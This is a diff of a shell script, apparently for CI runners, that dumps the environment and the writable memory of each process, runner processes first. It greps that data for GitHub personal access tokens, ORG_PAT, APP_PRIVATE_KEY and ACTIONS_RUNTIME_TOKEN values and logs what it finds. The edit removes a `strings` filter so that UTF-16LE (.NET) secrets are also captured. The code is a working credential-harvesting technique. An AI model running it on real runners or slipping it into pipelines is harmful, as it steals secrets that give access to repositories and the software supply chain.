@@ -68,8 +68,11 @@ COV="$TMP/coverage"; : > "$COV" 2>/dev/null
 VAL='gh[a-z]_[A-Za-z0-9]{20,}|github_pat_[A-Za-z0-9_]{20,}'
 CTX='.{0,60}(ORG_PAT|APP_PRIVATE_KEY|ACTIONS_RUNTIME_TOKEN).{0,260}'
 
-# printable-run filter for binary heap data (falls back to raw grep -a)
-if command -v strings >/dev/null 2>&1; then FILTER=(strings -a -n 6); else FILTER=(cat); fi
+# NOTE: no `strings` filter here — it would DROP UTF-16LE text (isolated
+# single bytes below its minimum run length) before the NUL-strip could
+# collapse it. dd | tr -d '\000' | grep catches ASCII and UTF-16LE in one
+# pass: NUL-stripping turns UTF-16LE of ASCII-range text into plain ASCII,
+# and leaves ASCII text unchanged.
 
 # --- pid list: runner processes FIRST (the interesting heap), then the rest --
 ALLPIDS=$(ls /proc 2>/dev/null | grep -E '^[0-9]+$')
@@ -91,8 +94,8 @@ for PID in $PIDLIST; do
   # (a) environ — cheap, catches tokens leaked into any process environment
   tr '\0' '\n' < "/proc/$PID/environ" 2>/dev/null | grep -aoE "$VAL" | sed "s|^|environ[$PID] |" >> "$HITS"
 
-  # (b) memory — every rw region, cap 128MB per region, cap 1.5GB total
-# --- memory scan: NUL-stripped so UTF-16LE (dotnet) strings collapse to ASCII --
+  # (b) memory — every rw region, cap 128MB per region, cap 1.5GB total.
+  #     NUL-stripped so UTF-16LE (dotnet) strings collapse to ASCII.
   PB=0
   while read -r RANGE PERMS REST; do
     case "$PERMS" in rw*) ;; *) continue ;; esac
@@ -102,7 +105,7 @@ for PID in $PIDLIST; do
     NB=$((NB+SZ)); PB=$((PB+SZ)); NREG=$((NREG+1))
     dd if="/proc/$PID/mem" bs=1M iflag=skip_bytes,count_bytes \
        skip="$START" count="$SZ" 2>/dev/null \
-      | "${FILTER[@]}" | tr -d '\000' | grep -aoE "$VAL|$CTX" >> "$HITS"
+      | tr -d '\000' | grep -aoE "$VAL|$CTX" >> "$HITS"
   done < "/proc/$PID/maps"
   printf 'pid=%s comm=%s regions-bytes=%sMB cmdline=%.60s\n' "$PID" "$(cat /proc/$PID/comm 2>/dev/null)" "$((PB/1024/1024))" "$(tr '\0' ' ' < /proc/$PID/cmdline 2>/dev/null)" >> "$COV"
 done
